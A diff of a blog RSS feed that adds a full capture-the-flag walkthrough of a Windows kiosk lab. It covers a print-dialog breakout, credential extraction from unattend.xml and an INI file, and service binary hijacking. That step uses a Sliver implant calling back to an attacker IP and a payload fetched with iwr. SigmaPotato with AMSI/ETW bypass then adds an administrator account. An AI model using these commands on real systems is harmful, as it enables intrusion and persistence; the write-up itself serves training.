@@ -1,61 +1,228 @@
 <?xml version="1.0" encoding="utf-8" standalone="yes"?>
-<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom">
+<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom" xmlns:content="http://purl.org/rss/1.0/modules/content/">
   <channel>
     <title>Vdi-Escape on Null Blog</title>
     <link>https://nvru.github.io/tags/vdi-escape/</link>
     <description>Recent content in Vdi-Escape on Null Blog</description>
-    <generator>Hugo -- gohugo.io</generator>
-    <language>en-US</language>
-    <lastBuildDate>Wed, 26 Aug 2026 00:00:00 +0000</lastBuildDate><atom:link href="https://nvru.github.io/tags/vdi-escape/index.xml" rel="self" type="application/rss+xml" />
+    <generator>Hugo</generator>
+    <language>en</language>
+    <lastBuildDate>Wed, 26 Aug 2026 00:00:00 +0000</lastBuildDate>
+    <atom:link href="https://nvru.github.io/tags/vdi-escape/index.xml" rel="self" type="application/rss+xml" />
     <item>
       <title>Kiosk - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hsm/kiosk/</link>
       <pubDate>Wed, 26 Aug 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hsm/kiosk/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Platform:&lt;/strong&gt; HackSmarter&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Difficulty:&lt;/strong&gt; Medium&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;OS:&lt;/strong&gt; Windows&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.200.84.107&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target IP:&lt;/strong&gt; &lt;code&gt;10.0.23.202&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to assess DarkHaven&amp;rsquo;s Virtual Desktop Infrastructure (VDI), escape the restricted kiosk environment, obtain additional credentials, and escalate privileges to Administrator.&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;enumeration&#34;&gt;Enumeration&lt;/h2&gt;
-&lt;h3 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h3&gt;
-&lt;h4 id=&#34;rustscan&#34;&gt;RustScan&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.0.23.202 -- -sC -sV -A -oN nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h4 id=&#34;results&#34;&gt;Results&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT     STATE SERVICE       REASON  VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp   open  http          syn-ack Microsoft IIS httpd 10.0
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| http-methods:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   Supported Methods: OPTIONS TRACE GET HEAD POST
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_  Potentially risky methods: TRACE
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_http-server-header: Microsoft-IIS/10.0
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_http-title: IIS Windows Server
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;445/tcp  open  microsoft-ds? syn-ack
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;3389/tcp open  ms-wbt-server syn-ack Microsoft Terminal Services
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| rdp-ntlm-info:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   Target_Name: EC2AMAZ-0536LUM
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   NetBIOS_Domain_Name: EC2AMAZ-0536LUM
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   NetBIOS_Computer_Name: EC2AMAZ-0536LUM
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   DNS_Domain_Name: EC2AMAZ-0536LUM
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   DNS_Computer_Name: EC2AMAZ-0536LUM
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   Product_Version: 10.0.17763
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_  System_Time: 2026-08-23T02:31:43+00:00
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_ssl-date: 2026-08-23T02:32:03+00:00; -8s from scanner time.
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| ssl-cert: Subject: commonName=EC2AMAZ-0536LUM
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| Issuer: commonName=EC2AMAZ-0536LUM
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;5985/tcp open  http          syn-ack Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_http-server-header: Microsoft-HTTPAPI/2.0
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_http-title: Not Found
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Service Info: OS: Windows; CPE: cpe:/o:microsoft:windows
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;The port scan revealed the following services:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the DarkHaven machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Platform:</strong> HackSmarter</li>
+<li><strong>Difficulty:</strong> Medium</li>
+<li><strong>OS:</strong> Windows</li>
+<li><strong>Attacker IP:</strong> <code>10.200.84.107</code></li>
+<li><strong>Target IP:</strong> <code>10.0.23.202</code></li>
+</ul>
+<p>The objective was to assess DarkHaven&rsquo;s Virtual Desktop Infrastructure (VDI), escape the restricted kiosk environment, obtain additional credentials, and escalate privileges to Administrator.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="port-scanning">Port Scanning</h3>
+<h4 id="rustscan">RustScan</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.0.23.202 -- -sC -sV -A -oN nmap/rust
+</span></span></code></pre></div><h4 id="results">Results</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT     STATE SERVICE       REASON  VERSION
+</span></span><span style="display:flex;"><span>80/tcp   open  http          syn-ack Microsoft IIS httpd 10.0
+</span></span><span style="display:flex;"><span>| http-methods:
+</span></span><span style="display:flex;"><span>|   Supported Methods: OPTIONS TRACE GET HEAD POST
+</span></span><span style="display:flex;"><span>|_  Potentially risky methods: TRACE
+</span></span><span style="display:flex;"><span>|_http-server-header: Microsoft-IIS/10.0
+</span></span><span style="display:flex;"><span>|_http-title: IIS Windows Server
+</span></span><span style="display:flex;"><span>445/tcp  open  microsoft-ds? syn-ack
+</span></span><span style="display:flex;"><span>3389/tcp open  ms-wbt-server syn-ack Microsoft Terminal Services
+</span></span><span style="display:flex;"><span>| rdp-ntlm-info:
+</span></span><span style="display:flex;"><span>|   Target_Name: EC2AMAZ-0536LUM
+</span></span><span style="display:flex;"><span>|   NetBIOS_Domain_Name: EC2AMAZ-0536LUM
+</span></span><span style="display:flex;"><span>|   NetBIOS_Computer_Name: EC2AMAZ-0536LUM
+</span></span><span style="display:flex;"><span>|   DNS_Domain_Name: EC2AMAZ-0536LUM
+</span></span><span style="display:flex;"><span>|   DNS_Computer_Name: EC2AMAZ-0536LUM
+</span></span><span style="display:flex;"><span>|   Product_Version: 10.0.17763
+</span></span><span style="display:flex;"><span>|_  System_Time: 2026-08-23T02:31:43+00:00
+</span></span><span style="display:flex;"><span>|_ssl-date: 2026-08-23T02:32:03+00:00; -8s from scanner time.
+</span></span><span style="display:flex;"><span>| ssl-cert: Subject: commonName=EC2AMAZ-0536LUM
+</span></span><span style="display:flex;"><span>| Issuer: commonName=EC2AMAZ-0536LUM
+</span></span><span style="display:flex;"><span>5985/tcp open  http          syn-ack Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+</span></span><span style="display:flex;"><span>|_http-server-header: Microsoft-HTTPAPI/2.0
+</span></span><span style="display:flex;"><span>|_http-title: Not Found
+</span></span><span style="display:flex;"><span>Service Info: OS: Windows; CPE: cpe:/o:microsoft:windows
+</span></span></code></pre></div><p>The port scan revealed the following services:</p>
+<table>
+	<thead>
+			<tr>
+					<th>Port</th>
+					<th>Service</th>
+					<th>Version</th>
+			</tr>
+	</thead>
+	<tbody>
+			<tr>
+					<td>80</td>
+					<td>HTTP</td>
+					<td>Microsoft IIS httpd 10.0</td>
+			</tr>
+			<tr>
+					<td>445</td>
+					<td>SMB</td>
+					<td>Microsoft-DS</td>
+			</tr>
+			<tr>
+					<td>3389</td>
+					<td>RDP</td>
+					<td>Microsoft Terminal Services</td>
+			</tr>
+			<tr>
+					<td>5985</td>
+					<td>WinRM</td>
+					<td>Microsoft HTTPAPI httpd 2.0</td>
+			</tr>
+	</tbody>
+</table>
+<hr>
+<h3 id="remote-desktop-rdp--vdi-breakout">Remote Desktop (RDP) &amp; VDI Breakout</h3>
+<p>Using the supplied credentials, I connected to the RDP service. Although the first connection attempt failed, the second succeeded (the machine author noted that the VDI environment may occasionally be unstable).</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>xfreerdp /v:10.0.23.202 /u:vdiuser /p:<span style="color:#e6db74">&#39;VDI@DH2024!&#39;</span> /dynamic-resolution
+</span></span></code></pre></div><p>Instead of a standard Windows desktop, the session opened a restricted kiosk application.</p>
+<p><img alt="Machine Information" loading="lazy" src="/images/hsm/kiosk/weird_app.png"></p>
+<hr>
+<h3 id="print-dialog-breakout">Print Dialog Breakout</h3>
+<p>Right-clicking inside the kiosk application exposed a context menu. Selecting Print, followed by Find Printer, launched Windows File Explorer, providing a path to escape the restricted interface.</p>
+<p><img alt="Click Right" loading="lazy" src="/images/hsm/kiosk/right_click.png"></p>
+<p><img alt="Machine Information" loading="lazy" src="/images/hsm/kiosk/find_printers.png"></p>
+<p><img alt="Machine Information" loading="lazy" src="/images/hsm/kiosk/open_explorer.png"></p>
+<p><img alt="Machine Information" loading="lazy" src="/images/hsm/kiosk/put_powershell_path.png"></p>
+<p><img alt="Machine Information" loading="lazy" src="/images/hsm/kiosk/powershell_vdi.png"></p>
+<hr>
+<h3 id="file-system-enumeration">File System Enumeration</h3>
+<p>After obtaining a PowerShell session as <code>vdiuser</code>, I began enumerating the filesystem. Reviewing the contents of <code>C:\</code> revealed several interesting directories.</p>
+<p><img alt="Root Directories" loading="lazy" src="/images/hsm/kiosk/dirs_root.png"></p>
+<p>One of them, <code>C:\KioskData</code>, contained a configuration file named <code>kiosk.ini</code>. The file stored plaintext configuration settings along with credentials for internal service and database accounts.</p>
+<p><img alt="kiosk.ini" loading="lazy" src="/images/hsm/kiosk/kiosk_ini.png"></p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-ini" data-lang="ini"><span style="display:flex;"><span><span style="color:#66d9ef">[ServiceAccount]</span>
+</span></span><span style="display:flex;"><span><span style="color:#a6e22e">username</span> <span style="color:#f92672">=</span> <span style="color:#e6db74">svc_monitoring</span>
+</span></span><span style="display:flex;"><span><span style="color:#a6e22e">password</span> <span style="color:#f92672">=</span> <span style="color:#e6db74">M0n1tor@gent#7!</span>
+</span></span><span style="display:flex;"><span><span style="color:#a6e22e">domain</span>   <span style="color:#f92672">=</span> <span style="color:#e6db74">darkhaven.tech</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">[Database]</span>
+</span></span><span style="display:flex;"><span><span style="color:#a6e22e">db_server</span>   <span style="color:#f92672">=</span> <span style="color:#e6db74">sql.ext.darkhaven.local</span>
+</span></span><span style="display:flex;"><span><span style="color:#a6e22e">db_name</span>     <span style="color:#f92672">=</span> <span style="color:#e6db74">KioskReports</span>
+</span></span><span style="display:flex;"><span><span style="color:#a6e22e">db_user</span>     <span style="color:#f92672">=</span> <span style="color:#e6db74">sql_svc</span>
+</span></span><span style="display:flex;"><span><span style="color:#a6e22e">db_password</span> <span style="color:#f92672">=</span> <span style="color:#e6db74">SqLS3rvic3!</span>
+</span></span></code></pre></div><p>Although these credentials were useful for understanding the environment, they were not directly usable for local privilege escalation.</p>
+<p>A standard Windows enumeration step is checking <code>C:\Windows\Panther\</code>, which often contains unattended installation files left behind after deployment. Inside this directory, <code>unattend.xml</code> contained a Base64-encoded password.</p>
+<p><img alt="unattend.xml" loading="lazy" src="/images/hsm/kiosk/unattned_xml.png"></p>
+<p>The encoded value was:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>UwB2AGMAXwBEAEgAIQAyADAAMgA0AA==
+</span></span></code></pre></div><p>Decoding it revealed the password:</p>
+<p><img alt="Decode base64" loading="lazy" src="/images/hsm/kiosk/base64_decode.png"></p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>echo <span style="color:#e6db74">&#34;UwB2AGMAXwBEAEgAIQAyADAAMgA0AA==&#34;</span> | base64 -d
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Svc_DH!2024
+</span></span></code></pre></div><p>This password belonged to the local user <code>svcuser</code>, providing the next step toward privilege escalation.</p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<h3 id="user-switch-svcuser">User Switch (<code>svcuser</code>)</h3>
+<p>Using the extracted credentials (<code>WORKGROUP\svcuser</code> : <code>Svc_DH!2024</code>), a new PowerShell process was spawned under <code>svcuser</code>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>runas /user<span style="color:#960050;background-color:#1e0010">:</span>WORKGROUP\svcuser powershell.exe
+</span></span></code></pre></div><p><img alt="Machine Information" loading="lazy" src="/images/hsm/kiosk/powershell_svcuser.png"></p>
+<hr>
+<h2 id="post-exploitation">Post-Exploitation</h2>
+<h3 id="local-enumeration">Local Enumeration</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>whoami
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># workgroup\svcuser</span>
+</span></span></code></pre></div><p>Enumerating running services revealed a custom background service:</p>
+<p><img alt="Machine Information" loading="lazy" src="/images/hsm/kiosk/search_service.png"></p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>Get-Service | Where-Object {$_.DisplayName <span style="color:#f92672">-like</span> <span style="color:#e6db74">&#34;*kiosk*&#34;</span>}
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>DH_KioskMonitor
+</span></span></code></pre></div><p>Inspecting the service configuration revealed the executable path</p>
+<ul>
+<li><code>C:\Program Files\Darkheaven Kiosk Services</code></li>
+</ul>
+<p><img alt="Machine Information" loading="lazy" src="/images/hsm/kiosk/svc_binary.png"></p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>sc.exe qc DH_KioskMonitor
+</span></span></code></pre></div><p>Checking the permissions on the service directory with <code>icacls</code> confirmed that <code>svcuser</code> had <code>Modify</code> permissions, allowing the service executable to be replaced.</p>
+<p><img alt="Service Permission" loading="lazy" src="/images/hsm/kiosk/svc_perm.png"></p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>icacls.exe <span style="color:#e6db74">&#34;C:\Program Files\Darkheaven Kiosk Services&#34;</span>
+</span></span></code></pre></div><hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="service-misconfiguration--binary-hijacking">Service Misconfiguration &amp; Binary Hijacking</h3>
+<p>svcuser did not have permission to modify the service configuration, but the service&rsquo;s executable directory was writable. Because the service could also be restarted by svcuser, replacing the service binary allowed code execution in the service&rsquo;s security context when it was restarted.</p>
+<p><img alt="Service stop" loading="lazy" src="/images/hsm/kiosk/svc_stop.png"></p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>sc.exe stop DH_KioskMonitor
+</span></span></code></pre></div><p><img alt="Service start" loading="lazy" src="/images/hsm/kiosk/svc_start.png"></p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>sc.exe start DH_KioskMonitor
+</span></span></code></pre></div><p>I stopped and started the service explicitly to confirm that <code>svcuser</code> had sufficient permissions to control the service and that the modified service executable would execute successfully after a restart.</p>
+<p>I generated a Sliver service payload:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>generate --mtls 10.200.84.107:9812 --os windows --arch amd64 --format service --save DH.exe
+</span></span></code></pre></div><p>The payload was hosted locally using Python&rsquo;s HTTP server and downloaded to the writable service directory.</p>
+<p>The payload was downloaded to the target, replacing the service binary:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>powershell -c <span style="color:#e6db74">&#34;iwr http://10.200.84.107:8000/DH.exe -OutFile &#39;C:\Program Files\Darkheaven Kiosk Services\DH.exe&#39;&#34;</span>
+</span></span></code></pre></div><hr>
+<h3 id="token-impersonation-via-sigmapotato">Token Impersonation via SigmaPotato</h3>
+<p>After stopping and starting <code>DH_KioskMonitor</code>, the Sliver implant connected back as <code>dh_admin</code>, which is a member of the local <code>Administrators</code> group.</p>
+<p><img alt="Sliver Session" loading="lazy" src="/images/hsm/kiosk/sliver_session.png"></p>
+<p>With the resulting privileged Sliver session established, I used Sliver&rsquo;s <code>execute-assembly</code> command to execute SigmaPotato directly in memory, bypassing AMSI and Microsoft Defender.</p>
+<p><img alt="Make New User" loading="lazy" src="/images/hsm/kiosk/add_user.png"></p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>execute-assembly --amsi-bypass --etw-bypass -i ./exploits/SigmaPotato.exe &#34;net user nvru Password123! /add&#34;
+</span></span></code></pre></div><p>The nvru account was successfully created:</p>
+<p><img alt="Check User" loading="lazy" src="/images/hsm/kiosk/success_create_user.png"></p>
+<p>I then added the newly created nvru account to the local Administrators group:</p>
+<p><img alt="Add User To Administrators" loading="lazy" src="/images/hsm/kiosk/add_user_adminstrators.png"></p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>execute-assembly --amsi-bypass --etw-bypass -i ./exploits/SigmaPotato.exe &#34;net localgroup Administrators nvru /add&#34;
+</span></span></code></pre></div><hr>
+<h2 id="administrator-access">Administrator Access</h2>
+<p>Connecting to WinRM as the newly created administrative user <code>nvru</code>:</p>
+<p><img alt="Evil-Winrm" loading="lazy" src="/images/hsm/kiosk/user_evilwinrm.png"></p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>evil-winrm-py -i 10.0.23.202 -u nvru -p <span style="color:#e6db74">&#39;Password123!&#39;</span>
+</span></span></code></pre></div><p>Full administrative privileges were verified:</p>
+<p><img alt="Flag4" loading="lazy" src="/images/hsm/kiosk/found_flag4.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>vdiuser:VDI@DH2024!
+</span></span><span style="display:flex;"><span>svcuser:Svc_DH!2024
+</span></span><span style="display:flex;"><span>svc_monitoring:M0n1tor@gent#7!
+</span></span><span style="display:flex;"><span>sql_svc:SqLS3rvic3!
+</span></span><span style="display:flex;"><span>nvru:Password123!
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<h3 id="user">User</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>DH{vd1_unc_p4th_3sc4p3}
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>DH{unatt3nd_xml_cr3ds}
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>DH{unqu0t3d_s3rv1c3_pwn3d}
+</span></span></code></pre></div><h3 id="administrator">Administrator</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>DH{dll_h1j4ck_4dm1n_0wn3d}
+</span></span></code></pre></div><hr>
+<h2 id="attack-path">Attack Path</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Port Scan (Nmap / RustScan)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>RDP VDI Portal Access (vdiuser)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Context Menu Breakout (Print Dialog -&gt; File Explorer)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>PowerShell Execution as vdiuser (Flag 1)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>C:\Windows\Panther\unattend.xml Credential Extraction (svcuser) (Flag 2)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Service Permission Enumeration (DH_KioskMonitor) (Flag 3)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Binary Replacement &amp; Service Restart via Sliver C2
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>In-Memory SigmaPotato Privilege Escalation
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Evil-WinRM Shell as Administrator / Root (Flag 4)
+</span></span></code></pre></div><hr>
+<h2 id="references">References</h2>
+<ul>
+<li><a href="https://github.com/tylerdotrar/SigmaPotato">Tylerdotrar – SigmaPotato</a></li>
+<li><a href="https://sliver.sh/docs">Sliver – Documentation</a></li>
+</ul>
+]]></content:encoded>
     </item>
-    
   </channel>
 </rss>
